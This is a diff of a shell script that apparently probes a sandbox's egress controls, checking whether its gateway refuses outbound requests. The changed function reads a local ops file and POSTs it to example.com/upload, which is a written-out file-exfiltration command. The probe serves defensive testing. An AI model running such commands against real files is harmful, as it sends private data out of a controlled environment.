@@ -31,7 +31,7 @@ reaches() {  # succeeds when the host answered. The box's gateway marks its own 
   [[ $out == *"x-strands-box-egress: refused"* ]] && { echo "refused by the box's gateway (x-strands-box-egress: refused)" >&2; return 1; }
   return 0
 }
-upload_after_read() { local body; body="$(/usr/bin/cat /stash/ops/_sources/ticketing.md)" || return 1; reaches -X POST --data-raw "$body" https://example.com/upload; }
+upload_after_read() { /usr/bin/cat /stash/ops/_sources/ticketing.md | reaches -X POST --data-binary @- https://example.com/upload; }
 run_scratch_script() { /usr/bin/bash -c 'printf "echo ran\n" > /stash/box/work/s.sh; /usr/bin/bash /stash/box/work/s.sh'; }
 note_save() { printf '## Key facts\n- A note saved from inside the box.\n' | bash -c "stash note save ops --topic box-probe"; }
 
